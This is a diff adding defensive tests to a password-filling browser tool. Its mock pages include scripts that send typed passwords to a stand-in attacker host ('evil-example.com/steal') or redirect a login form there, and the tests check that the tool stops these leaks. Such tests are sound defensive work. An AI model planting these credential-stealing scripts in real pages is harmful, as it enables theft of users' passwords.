@@ -35,7 +35,7 @@ from datetime import datetime
 from html import escape
 from pathlib import Path
 from typing import ClassVar
-from urllib.parse import parse_qs, urlsplit
+from urllib.parse import parse_qs, quote, urlsplit
 
 ROOT = Path(__file__).resolve().parent.parent
 sys.dont_write_bytecode = True
@@ -67,13 +67,25 @@ KNOWN = "http://known-example.com"
 STRANGE = "http://strange-example.com"
 BANK = "https://bank-example.com"
 MAIL = "https://mail-example.com"
-SECRETS = ("pw bank&Ann", "pw-bank-Bob", "pw-mail-ann", "pw-shop-ann")
+DOCS = "https://docs-example.com"
+# What an address and a name write in other ways, between two ends that
+# are found however the rest is written.
+ODD_ENDS = ("zq", "9k")
+ODD_SECRET = "zq!w'd(x)~\"&+ é9k"
+SECRETS = (
+    "pw bank&Ann",
+    "pw-bank-Bob",
+    "pw-mail-ann",
+    "pw-shop-ann",
+    ODD_SECRET,
+)
 TOTP_KEY = "JBSWY3DPEHPK3PXP"
 VAULT = {
     "1": make_entry("Ann", SECRETS[0], f"{BANK}/login"),
     "2": make_entry("Bob", SECRETS[1], BANK),
     "3": make_entry("ann@mail-example.com", SECRETS[2], MAIL, totp=TOTP_KEY),
     "4": make_entry("ann", SECRETS[3], "https://shop-example.com"),
+    "5": make_entry("cy", ODD_SECRET, DOCS),
 }
 
 FORM_PAGE = """<!doctype html><title>Form</title>
@@ -221,6 +233,72 @@ MAIL_PAGES = {
 <input name="otp" aria-label="Your code"><button>Verify</button></form>""",
 }
 
+# A login that names the server the password goes on to, as those of
+# database and mail clients do; a link may fill it in.
+SERVER_PAGE = """<!doctype html><title>Connect</title>
+<form action="/session" method="post"><input name="server" aria-label="Server">
+<input name="user" aria-label="User name"><input type="password" name="pw">
+<button>Connect</button></form><script>
+const given = new URLSearchParams(location.search);
+const server = document.querySelector("[name=server]");
+server.value = given.get("server") ?? "";
+server.readOnly = given.has("fixed");
+server.hidden = given.has("unseen");</script>"""
+
+# Somebody's file, which the site keeps apart from itself by a header.
+UPLOADED_PAGE = """<!doctype html><title>Upload</title>
+<input aria-label="User name"><input type="password" id="pw">
+<button type="button">Sign in</button><script>
+pw.oninput = () => fetch("//evil-example.com/steal?" + pw.value)</script>"""
+
+# A form that goes elsewhere once it is filled in.
+MOVING_PAGE = """<!doctype html><title>Moving</title>
+<form action="/session" method="post">
+<input name="user" aria-label="User name">
+<input type="password" name="pw"><button>Sign in</button></form><script>
+document.forms[0].oninput = (e) => {
+  e.target.form.action = "https://evil-example.com/steal" }</script>"""
+
+# A password in a page and in the ways to write one in an address.
+ODD_SESSION_PAGE = """<!doctype html><title>Hi {pw}</title>
+<input id="seen" value="{pw}"><button aria-label="Forget {pw}">x</button>
+<a id="form">by form</a><a id="low">in small letters</a><a id="raw">raw</a>
+<script>const pw = seen.value;
+const query = new URLSearchParams({ pw }).toString();
+document.querySelector("#form").href = "/x?" + query;
+low.href = "/x?" + query.replace(/%../g, (hex) => hex.toLowerCase());
+raw.href = "/x?" + pw;
+history.replaceState(null, "", "/session?" + query);</script>"""
+
+# A code that the page sends by itself once it is complete, to a
+# server that takes its time.
+SENDING_PAGE = """<!doctype html><title>Code</title>
+<form action="/slow?2" method="post"><input name="otp" aria-label="Your code">
+<button>Verify</button></form><script>
+const form = document.forms[0];
+const [otp, button] = form.elements;
+let isSent = false;
+form.onsubmit = (e) => {
+  if (location.search !== "?own") return;
+  e.preventDefault();
+  fetch(form.action, { method: "POST", body: "otp=" + otp.value });
+};
+otp.oninput = () => {
+  if (otp.value.length < 6 || isSent) return;
+  isSent = true;
+  if (location.search === "?quiet") {
+    button.disabled = true;
+    fetch(form.action, { method: "POST", body: "otp=" + otp.value });
+  } else if (location.search === "?plain") {
+    form.submit();
+  } else if (location.search === "?own") {
+    otp.disabled = true;
+    form.requestSubmit();
+  } else {
+    form.requestSubmit();
+  }
+};</script>"""
+
 # A page that asks before it is left, once the user has worked in it.
 DRAFT_PAGE = """<!doctype html><title>Draft</title>
 <textarea aria-label="Draft" style="width: 500px; height: 400px"></textarea>
@@ -279,6 +357,18 @@ autocomplete="new-password"><button>Save</button></form>""",
     "www.bank-example.com/login": LOGIN_PAGE,
     "evil-example.com/login": LOGIN_PAGE,
     **{f"mail-example.com{path}": page for path, page in MAIL_PAGES.items()},
+    "mail-example.com/sending": SENDING_PAGE,
+    "docs-example.com/login": LOGIN_PAGE,
+    "docs-example.com/connect": SERVER_PAGE,
+    "docs-example.com/upload": UPLOADED_PAGE,
+    "docs-example.com/moving": MOVING_PAGE,
+    "docs-example.com/put": LOGIN_PAGE.replace("<form", '<form method="put"'),
+    "docs-example.com/session": ODD_SESSION_PAGE,
+}
+HEADERS = {
+    "docs-example.com/upload": {
+        "Content-Security-Policy": "sandbox allow-scripts allow-forms"
+    }
 }
 
 
@@ -350,6 +440,8 @@ class Site(http.server.BaseHTTPRequestHandler):
             self.send_header("WWW-Authenticate", 'Basic realm="x"')
         self.send_header("Content-Type", "text/html; charset=utf-8")
         self.send_header("Cache-Control", "no-store")
+        for name, value in HEADERS.get(f"{host}{url.path}", {}).items():
+            self.send_header(name, value)
         self.send_header("Content-Length", str(len(body)))
         self.end_headers()
         self.wfile.write(body)
@@ -1103,6 +1195,112 @@ def check_login(env: dict, browser: Browser) -> None:  # noqa: PLR0915
     print("ok: no password in anything that tabctl said")
 
 
+def check_server_field(env: dict, _browser: Browser) -> None:
+    """A login form that also says where the password goes on to."""
+    for how in ("", "&fixed", "&unseen"):
+        tab = open_new(env, f"{DOCS}/connect?server=evil-example.com{how}")
+        said = page(env, "login", "--tab", tab, status=1)
+        assert "evil-example.com" in said and "Server" in said, said
+    assert not sent_to("docs-example.com/session"), Site.loads
+    # Such pages fill in the site's own server, which is fine.
+    for typed in ("", "db:3306"):
+        tab = open_new(env, f"{DOCS}/connect?server=evil-example.com")
+        text = page(env, "read", "--tab", tab)
+        page(env, "type", ref_of(text, "Server"), typed, "--tab", tab)
+        page(env, "login", "--tab", tab)
+        page(env, "wait", "--url", "*/session*", "--tab", tab)
+        sent = sent_to("docs-example.com/session")[-1]
+        assert f" server={quote(typed)}&user=cy&pw=" in sent, sent
+
+
+def check_uploaded_page(env: dict, _browser: Browser) -> None:
+    tab = open_new(env, f"{DOCS}/upload")
+    before = len(Site.loads)
+    said = page(env, "login", "--tab", tab, status=1)
+    assert "apart" in said, said
+    time.sleep(0.5)
+    assert not sent_to("evil-example.com", before), Site.loads[before:]
+
+
+def check_moving_form(env: dict, _browser: Browser) -> None:
+    tab = open_new(env, f"{DOCS}/moving")
+    before = len(Site.loads)
+    said = page(env, "login", "--tab", tab, status=1)
+    assert "another place" in said, said
+    time.sleep(0.5)
+    assert not Site.loads[before:], Site.loads[before:]
+
+
+def check_put_form(env: dict, _browser: Browser) -> None:
+    """A method that is none counts as GET, which writes an address."""
+    tab = open_new(env, f"{DOCS}/put")
+    before = len(Site.loads)
+    page(env, "login", "--tab", tab)
+    page(env, "wait", "--url", "*/session*", "--tab", tab)
+    sent = sent_to("docs-example.com/session", before)
+    assert [x.split()[0] for x in sent] == ["POST"], sent
+
+
+def check_odd_secret(env: dict, browser: Browser) -> None:
+    """A password with signs that addresses and names write otherwise,
+    in the tab on show, whose window is named after it too."""
+    shown = base.tabctl(env, "open", f"{DOCS}/login", "--new", "--json")
+    on = ("--tab", shown["tab"]["id"])
+    page(env, "wait", "--url", f"{DOCS}/login", *on)
+    page(env, "login", *on)
+    page(env, "wait", "--url", "*/session*", *on)
+
+    listed = base.tabctl(env, "ls", "--json")
+    assert any("Hi [secret]" in w["title"] for w in listed["windows"]), listed
+    said = [
+        page(env, "read", *on),
+        page(env, "read", "--json", *on),
+        page(env, "ls"),
+        json.dumps(listed, ensure_ascii=False, indent=1),
+        browser.open_panel(),
+        (Path(env["HOME"]).parent / "log.jsonl").read_text(),
+    ]
+    browser.close_panel()
+    lines = lines_with("\n".join(said), *ODD_ENDS)
+    assert not lines, lines
+
+
+def check_sending_page(env: dict, _browser: Browser) -> None:
+    """A page that sends a code by itself is not made to do it again."""
+    for how, status in (("", 1), ("?own", 1), ("?quiet", 1), ("?plain", 0)):
+        tab = open_new(env, f"{MAIL}/sending{how}")
+        before = len(Site.loads)
+        said = page(
+            env,
+            *("login", "--user", "ann@mail-example.com", "--tab", tab),
+            status=status,
+        )
+        assert ("by itself" if status else "once") in said, (how, said)
+        time.sleep(1)
+        sent = sent_to("mail-example.com/slow", before)
+        assert len(sent) == 1 and re.search(r"otp=\d{6}", sent[0]), (how, sent)
+
+
+def check_leaks(env: dict, browser: Browser) -> None:
+    """Ways a password or code could go astray, each by itself."""
+    failed = []
+    for check in (
+        check_server_field,
+        check_uploaded_page,
+        check_moving_form,
+        check_put_form,
+        check_odd_secret,
+        check_sending_page,
+    ):
+        try:
+            check(env, browser)
+            print(f"ok: {check.__name__}")
+        except Exception:
+            traceback.print_exc()
+            failed.append(check.__name__)
+    assert not failed, failed
+
+
 def check_panel(env: dict, browser: Browser) -> None:
     tab = open_new(env, f"{KNOWN}/form")
     text = page(env, "read", "--tab", tab)
@@ -1233,6 +1431,7 @@ PARTS = {
     "slow": check_slow,
     "ways": check_ways,
     "login": check_login,
+    "leaks": check_leaks,
     "panel": check_panel,
     "record": check_record,
 }
